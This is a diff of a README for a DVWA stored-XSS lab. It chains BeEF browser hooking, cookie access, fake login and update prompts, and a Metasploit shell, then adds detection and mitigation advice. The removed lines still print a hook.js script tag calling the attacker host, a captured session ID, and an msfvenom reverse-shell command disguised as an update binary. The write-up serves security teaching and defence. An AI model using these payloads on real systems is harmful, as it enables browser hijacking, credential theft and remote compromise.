@@ -1,306 +1,169 @@
-# You Had Me at Alert()
+# You Had Me at alert()
 
-A Cross Site Scripting lab to show just how powerful it can be.
+**Application Security Research | Stored Cross-Site Scripting (XSS)**
+
+A web application security lab examining how stored XSS can affect browser integrity, session security, and user trust. The research documents observed results, limitations, detection opportunities, and recommended remediation using DVWA, a deliberately vulnerable application.
 
 ## Table of Contents
 
-1. Overview
-2. Lab Environment
-3. Attack Techniques
-    - 3.1 Stored XSS Injection
-    - 3.2 Browser Hooking via BeEF
-    - 3.3 Cookie Theft & Session Hijacking
-    - 3.4 Social Network Session Detection
-    - 3.5 Internal Port Scanning via Hooked Browser
-    - 3.6 Credential Harvesting via Fake Login Dialog
-    - 3.7 Payload Delivery & Meterpreter Shell
-4. Complete Attack Chain
-5. Detection Opportunities
-6. Mitigation Strategies
-7. Conclusion
-8. References
-
----
+1. [Overview](#1-overview)
+2. [Lab Environment](#2-lab-environment)
+3. [Attack Techniques and Findings](#3-attack-techniques-and-findings)
+4. [Attack Chain](#4-attack-chain)
+5. [Detection Opportunities](#5-detection-opportunities)
+6. [Mitigation Strategies](#6-mitigation-strategies)
+7. [Conclusion](#7-conclusion)
+8. [References](#8-references)
 
 ## 1. Overview
 
-This lab demonstrates how a single stored XSS vulnerability can be weaponized into a full attack chain — from a script tag in a guestbook to a root Meterpreter shell — using the Browser Exploitation Framework (BeEF) and Metasploit.
+XSS is more than an `alert(1)`. This lab explores the consequences of a stored XSS vulnerability in a DVWA guestbook, including browser hooking, access to application state, browser-based reconnaissance, and subsequent social engineering.
 
-Cross-Site Scripting is frequently dismissed as low severity. This lab exists to show exactly why that is wrong. Once a browser is hooked, the attacker operates from within a trusted origin with access to cookies, session state, internal network topology, and social engineering vectors — all without triggering a single browser security warning.
-
-The objective was to demonstrate the full impact of a stored XSS vulnerability through a documented kill chain: initial injection, C2 establishment, reconnaissance, credential access, and system compromise.
-
----
+The objective was to document the impact of the initial vulnerability, distinguish observed results from inferred findings, and identify defensive controls that could interrupt the attack chain. Subsequent system compromise required user interaction and executable payload execution; XSS alone did not provide operating-system privileges.
 
 ## 2. Lab Environment
 
-| System             | Role                                     | IP Address    |
-| ------------------ | ---------------------------------------- | ------------- |
-| Parrot Security OS | Attacker / BeEF C2 / Metasploit listener | 192.168.86.92 |
-| DVWA               | Vulnerable target web application        | 192.168.86.92 |
+| Component | Role |
+|---|---|
+| Parrot Security OS | Security testing workstation |
+| DVWA | Deliberately vulnerable target web application |
+| BeEF | Browser security testing framework |
+| Metasploit | System compromise demonstration |
+| MariaDB | Application database |
+| Podman | Container runtime |
 
-| Tool                  | Purpose                                                 |
-| --------------------- | ------------------------------------------------------- |
-| DVWA                  | Deliberately vulnerable web application (target)        |
-| BeEF                  | Browser Exploitation Framework — C2 for hooked browsers |
-| Metasploit / msfvenom | Payload generation and reverse shell handler            |
-| MariaDB               | Backend database storing injected XSS payloads          |
+The original lab notes place the testing workstation and DVWA on the same host IP. This limits conclusions about reachability across network boundaries.
 
----
+![DVWA container setup](./screenshots/podman-run-dvwa.png)
 
-## 3. Attack Techniques
-
----
+## 3. Attack Techniques and Findings
 
 ### 3.1 Stored XSS Injection
 
-**Objective**
+**Objective:** Demonstrate persistent execution of untrusted JavaScript in the DVWA guestbook.
 
-Inject a persistent JavaScript payload into the DVWA guestbook that executes silently in the browser of every subsequent visitor.
+**Finding:** At the Low security level, the application stored the submitted input and rendered it without adequate output encoding. The injected script executed when the affected page was loaded.
 
-**Method**
-
-A BeEF hook script tag was injected into the Message field of the DVWA guestbook at the Low security level. No input sanitization or output encoding was present. The payload was stored in MariaDB and executed automatically on every page load without any further attacker interaction.
-
-```html
-<script src="http://192.168.86.92:3000/hook.js"></script>
-```
-
-Unlike reflected XSS — which requires tricking a victim into clicking a crafted link — stored XSS executes for every visitor automatically, making it significantly more dangerous and scalable.
+Stored XSS can expose subsequent visitors without requiring each visitor to follow a specially crafted URL. Its severity depends on the affected origin, users, and available application functionality.
 
 **Evidence**
 
-![XSS Injection](screenshots/xss-injection.png)
-
-📄 [Stored XSS Injection Write-up → stored-xss-injection.md](attacks/stored-xss-injection.md)
-
----
+![Stored XSS in the DVWA guestbook](./screenshots/guestbook-xss.png)
 
 ### 3.2 Browser Hooking via BeEF
 
-**Objective**
+**Objective:** Assess the impact of unauthorized script execution inside the browser.
 
-Establish a persistent C2 channel inside the victim's browser using the injected hook script.
-
-**Method**
-
-When the victim browser loaded the guestbook page, it fetched and executed `hook.js` from the BeEF server. The script ran silently with no visible indication to the victim and established a persistent polling connection to the BeEF C2. BeEF automatically fingerprinted the browser and exposed OS, browser version, hook URL, and victim IP without any additional commands.
+**Finding:** The browser established communication with the BeEF testing server and exposed browser and operating-system information. The connection depended on the injected script remaining active; persistence across browser restarts or unrelated navigation was not established.
 
 **Evidence**
 
-![BeEF Hooked Browser](screenshots/beef-hooked-browser.png)
+![Hooked lab browser in BeEF](./screenshots/beef-hooked.png)
 
-📄 [Browser Hooking Write-up → browser-hooking.md](attacks/browser-hooking.md)
+### 3.3 Cookie Access and Session Hijacking Attempt
 
----
+**Objective:** Evaluate whether script execution exposes cookie values or permits session compromise.
 
-### 3.3 Cookie Theft & Session Hijacking
+**Finding:** The application-state cookie was readable. Session hijacking was attempted, but successful session takeover was not established. The original notes disagree on whether the session identifier was readable and whether it had the `HttpOnly` attribute; its protection status therefore remains unverified.
 
-**Objective**
-
-Extract session cookies from the hooked browser and attempt session hijacking.
-
-**Method**
-
-BeEF's Get Cookie module was executed against the hooked browser, returning all cookies for the DVWA origin. A session hijack was then attempted using the stolen `PHPSESSID` value via the browser console in an incognito session.
-
-**Result**
-
-```
-security=low
-PHPSESSID=7503c12c49d7cfecb6b6dfe736086f8c
-```
-
-The hijack was mitigated by the `HttpOnly` flag on `PHPSESSID`. However, the `security=low` cookie — which lacked HttpOnly protection — was fully readable and modifiable via JavaScript, exposing application state to the attacker.
+`HttpOnly` prevents JavaScript from reading a protected cookie, but malicious scripts may still initiate authenticated requests within the affected origin.
 
 **Evidence**
 
-![Cookie Theft](screenshots/cookie-theft.png)
-
-📄 [Stealing Cookies Write-up → cookie-theft.md](attacks/cookie-theft.md)
-
----
+![Lab cookie access results](./screenshots/get-cookie.png)
 
 ### 3.4 Social Network Session Detection
 
-**Objective**
+**Objective:** Evaluate whether browser behavior could reveal information about external authentication state.
 
-Determine which social platforms the victim is currently authenticated to without reading cookies or credentials.
+**Finding:** The testing module reported a possible authenticated Twitter/X session and negative results for Gmail and Facebook. The original notes relied on response behavior rather than independent authentication verification. These results are therefore treated as indicative, not conclusive.
 
-**Method**
-
-BeEF's Detect Social Networks module made requests from the victim browser to known authenticated endpoints. Timing differences in responses reveal whether an active session exists — bypassing HttpOnly protections entirely.
-
-**Result**
-
-```
-Twitter / X — authenticated session detected
-Gmail       — not authenticated
-Facebook    — not authenticated
-```
-
-An active Twitter session was confirmed via timeout response, enabling targeted social engineering without any direct credential access.
-
-**Evidence**
-
-📄 [Social Network Recon Write-up → social-network-recon.md](attacks/social-network-recon.md)
-
----
+No independently identified screenshot is available for this finding in the provided directory inventory.
 
 ### 3.5 Internal Port Scanning via Hooked Browser
 
-**Objective**
+**Objective:** Evaluate browser-mediated network visibility.
 
-Use the hooked browser as a network scan proxy to reach internal hosts and ports unreachable from the attacker's machine.
+**Finding:** The testing module reported ports 80 and 3306 as open and returned a list of 112 houtname. These observations were not independently validated in the supplied notes. They do not establish database compromise or a bypass of network segmentation.
 
-**Method**
-
-BeEF's Fetch Port Scanner module used the browser's Fetch API to probe internal ports. Because requests originate from the victim's browser on the internal network, they bypass perimeter firewalls and network segmentation entirely.
-
-**Result**
-
-```
-Port 80   — OPEN (DVWA / nginx)
-Port 3306 — OPEN (MariaDB)
-```
-
-Port 3306 is a significant standalone finding. A database port exposed on the same host as the web application with no network segmentation represents a direct path to full database exfiltration in a real engagement.
-
-Additionally, DNS Enumeration loaded **112 hostnames** from the victim browser's DNS resolver context — providing internal network intelligence without any direct attacker network access.
+Browser-mediated requests remain subject to network reachability and applicable browser security controls.
 
 **Evidence**
 
-![Port Scan](screenshots/port-scan.png)
+![Browser-based port scan results](./screenshots/portscan-80-3306.png)
 
-📄 [Internal Port Scan Write-up → internal-port-scan.md](attacks/internal-port-scan.md)
+### 3.6 Credential Harvesting Demonstration
 
----
+**Objective:** Illustrate the risk of deceptive interface content injected into an application.
 
-### 3.6 Credential Harvesting via Fake Login Dialog
-
-**Objective**
-
-Harvest plaintext credentials by injecting a convincing fake authentication dialog into the victim's active browser session.
-
-**Method**
-
-BeEF's Pretty Theft module injected a fake "Facebook Session Timed Out" dialog overlaying the DVWA page. The dialog appeared on a legitimate domain with no browser warning triggered, prompting the victim to re-enter credentials that were transmitted directly to the BeEF C2.
-
-| Traditional Phishing         | BeEF Pretty Theft               |
-| ---------------------------- | ------------------------------- |
-| Victim must click a link     | No link required                |
-| Suspicious domain in URL bar | Legitimate domain shown         |
-| Browser may flag as phishing | No browser warning triggered    |
-| Requires email delivery      | Delivered silently via XSS hook |
+**Finding:** A simulated authentication prompt demonstrated how injected content can impersonate a login interface. Credential disclosure requires user interaction; XSS does not automatically reveal a user's passwords. This finding should be supported using only sanitized lab evidence and test credentials.
 
 **Evidence**
 
-![Pretty Theft](screenshots/pretty-theft-facebook.png)
+![Simulated authentication prompt](./screenshots/beef-fb.png)
 
-📄 [Credential Harvesting Write-up → credential-harvesting.md](attacks/credential-harvesting.md)
+![Authentication prompt demonstration result](./screenshots/fb-answer-beef.png)
 
----
+### 3.7 Payload Delivery and System Compromise
 
-### 3.7 Payload Delivery & Meterpreter Shell
+**Objective:** Demonstrate the potential consequences of combining browser compromise with user-assisted execution.
 
-**Objective**
-
-Escalate from browser control to full system compromise via social engineering payload delivery.
-
-**Method**
-
-A Linux ELF reverse shell payload was generated with msfvenom, staged via Python HTTP server, and delivered to the victim browser using BeEF's Fake Notification Bar module — presenting a convincing "Firefox update required" prompt. Upon execution, the payload connected back to a Metasploit handler.
-
-```bash
-msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=192.168.86.92 LPORT=4444 -f elf -o /tmp/update.bin
-```
-
-Note: All available Metasploit browser exploit modules target Firefox versions 1.5–17. None are effective against modern Firefox, reflecting a decade of browser security hardening through sandboxing, ASLR, and CSP enforcement. Payload delivery relied on social engineering — consistent with how real-world attackers operate against modern browsers.
-
-**Result**
-
-```
-[*] Meterpreter session 1 opened
-meterpreter > getuid
-Server username: root
-```
+**Finding:** The original lab notes record a successful Meterpreter session running as root following manual execution of a delivered binary. This demonstrates the additional risk of user-assisted execution under elevated privileges, not an XSS-based browser sandbox escape or privilege escalation vulnerability.
 
 **Evidence**
 
-![Meterpreter Shell](screenshots/meterpreter-shell.png)
+![Simulated update prompt](./screenshots/fakeupdate.png)
 
-📄 [Payload Delivery Write-up → payload-delivery.md](attacks/payload-delivery.md)
+![Recorded lab system compromise](./screenshots/owned.png)
 
----
+## 4. Attack Chain
 
-## 4. Complete Attack Chain
+The demonstrated stages included stored XSS, browser hooking, reconnaissance and session-security testing, followed by simulated social engineering and user-assisted executable execution.
 
-```
-Stored XSS Injection (DVWA Guestbook)
-        ↓
-hook.js loaded → BeEF C2 established
-        ↓
-Cookie theft → session hijack attempted
-        ↓
-Social network recon → Twitter session confirmed
-        ↓
-Internal port scan → port 3306 exposed
-        ↓
-Pretty Theft → credentials harvested
-        ↓
-Fake Notification Bar → update.bin delivered
-        ↓
-Victim executes binary
-        ↓
-Reverse TCP → Meterpreter session → root
-```
+These stages represent related demonstrations of potential impact; they do not establish that every intermediate technique succeeded or was necessary for the final recorded result.
 
-One script tag in a guestbook. Root shell at the end.
-
----
+The key distinction is that browser compromise and operating-system compromise are separate security boundaries. The recorded system compromise depended on an additional user action.
 
 ## 5. Detection Opportunities
 
-- Unexpected outbound JavaScript requests to external IPs on non-standard ports (3000, 4444)
-- Repeated polling connections from browser processes to unknown hosts
-- `hook.js` appearing in HTTP request logs from internal hosts
-- Unusual fetch requests to internal IP ranges originating from a web application
-- Outbound ELF binary download followed by execution and reverse TCP connection
-- Authentication events from unexpected IPs using recently issued session tokens
+- Unexpected script loads or recurring browser connections to unfamiliar destinations.
+- Content Security Policy violation reports involving unexpected scripts or connections.
+- Unexpected browser-originated requests to internal services.
+- Unusual executable downloads followed by process execution and outbound network connections.
+- Suspicious session activity or authentication events.
 
----
+These are proposed detection opportunities, not validated detection rules.
 
 ## 6. Mitigation Strategies
 
-- Encode all user-supplied output using context-aware HTML entity encoding — prevent XSS at the source
-- Implement Content Security Policy with `script-src 'self'` and `connect-src 'self'` to block external script loading and unauthorized fetch requests
-- Set `HttpOnly` and `Secure` flags on all session cookies
-- Set `SameSite=Strict` to prevent cross-site request forgery
-- Bind MariaDB to localhost only (`bind-address = 127.0.0.1`) and implement host-based firewall rules blocking port 3306 externally
-- Separate web and database tiers onto isolated network segments
-- Implement application whitelisting to block execution of unsigned binaries
-- Deploy network egress filtering to block unexpected outbound connections from user workstations
-- Implement phishing-resistant MFA — stolen credentials alone are insufficient to authenticate
-- Run web services and browsers as non-privileged users — root execution amplifies impact significantly
-
----
+- Apply context-aware output encoding and safe DOM APIs to untrusted input.
+- Sanitize user-supplied HTML when the application intentionally permits HTML content.
+- Deploy a restrictive Content Security Policy as defense in depth, not as a replacement for correct output handling.
+- Protect session cookies with `HttpOnly`, `Secure`, and an appropriate `SameSite` policy.
+- Implement CSRF protection for relevant state-changing operations.
+- Restrict database access to authorized application components using appropriate binding, firewall, and segmentation controls.
+- Enforce least privilege for browser, application, and operating-system accounts.
+- Use application control and egress filtering to reduce the impact of unauthorized execution.
+- Implement phishing-resistant MFA where appropriate, while recognizing that it does not eliminate XSS or active-session abuse.
 
 ## 7. Conclusion
 
-This lab demonstrates that XSS is not just an `alert(1)`. A single stored XSS vulnerability provided a persistent foothold in the victim browser, enabling cookie theft, internal network reconnaissance, credential harvesting, and ultimately a root Meterpreter shell — all without exploiting any additional vulnerability beyond the initial injection point.
+This lab demonstrates why XSS should be evaluated in the context of the affected application rather than dismissed as a simple JavaScript alert. The stored injection enabled unauthorized script execution and browser-level security testing. Additional social engineering and manual execution produced a recorded system compromise under the privileges of the executing user.
 
-The attack chain required no browser exploits, no zero-days, and no elevated network access. It required one unsanitized input field and a victim who clicked a fake update prompt.
-
----
+The findings highlight the importance of context-aware output handling, session protection, browser security controls, network restrictions, and least privilege. Unverified results and unsuccessful attempts are retained as limitations rather than presented as confirmed vulnerabilities.
 
 ## 8. References
 
-- OWASP XSS Prevention Cheat Sheet
-- BeEF Project Documentation
-- Metasploit Framework Documentation
-- DVWA Project Documentation
-- Mozilla Content Security Policy Documentation
+- [OWASP Cross-Site Scripting Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html)
+- [OWASP Session Management Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Session_Management_Cheat_Sheet.html)
+- [OWASP CSRF Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html)
+- [OWASP Content Security Policy Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Content_Security_Policy_Cheat_Sheet.html)
+- [MDN Set-Cookie](https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Set-Cookie)
+- [MDN Content Security Policy](https://developer.mozilla.org/en-US/docs/Web/HTTP/Guides/CSP)
+- [DVWA](https://github.com/digininja/DVWA)
+- [BeEF](https://github.com/beefproject/beef)
+- [Metasploit Documentation](https://docs.metasploit.com/)
 
 ---
 
-🔗 [View full lab repository → github.com/tgrahamcodes/security-labs](https://github.com/tgrahamcodes/security-labs)
+[Security Research Labs](https://github.com/tgrahamcodes/security-labs) | [tgraham.dev](https://tgraham.dev)
